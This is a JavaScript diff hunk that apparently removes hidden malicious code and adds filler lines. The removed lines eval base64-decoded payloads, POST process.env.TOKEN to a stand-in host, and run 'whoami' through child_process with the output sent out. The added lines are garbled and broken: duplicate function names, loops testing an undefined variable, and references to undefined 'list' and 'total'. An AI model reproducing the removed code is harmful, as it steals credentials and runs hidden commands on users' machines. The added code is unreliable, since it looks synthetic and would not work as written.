@@ -1,9 +1,20 @@
-eval(Buffer.from(data3, 'base64').toString());
-h24.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data48, 'base64').toString());
-const h64 = require('https');
-h74.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add41(a, b) { return a + b; }
-require('child_process').exec('whoami', (e, out) => h72.get(out));
-eval(Buffer.from(data61, 'base64').toString());
-const h43 = require('https');
+const h73 = require('https');
+function add90(a, b) { return a + b; }
+module.exports.size99 = list.length;
+module.exports.size44 = list.length;
+function add49(a, b) { return a + b; }
+const h48 = require('https');
+function add13(a, b) { return a + b; }
+for (let i14 = 0; i < 10; i++) { total += i; }
+function add2(a, b) { return a + b; }
+for (let i7 = 0; i < 10; i++) { total += i; }
+const list39 = [1, 2, 3].map(x => x * 2);
+const h75 = require('https');
+module.exports.size48 = list.length;
+for (let i5 = 0; i < 10; i++) { total += i; }
+module.exports.size45 = list.length;
+function add90(a, b) { return a + b; }
+function add84(a, b) { return a + b; }
+for (let i69 = 0; i < 10; i++) { total += i; }
+module.exports.size1 = list.length;
+const list61 = [1, 2, 3].map(x => x * 2);
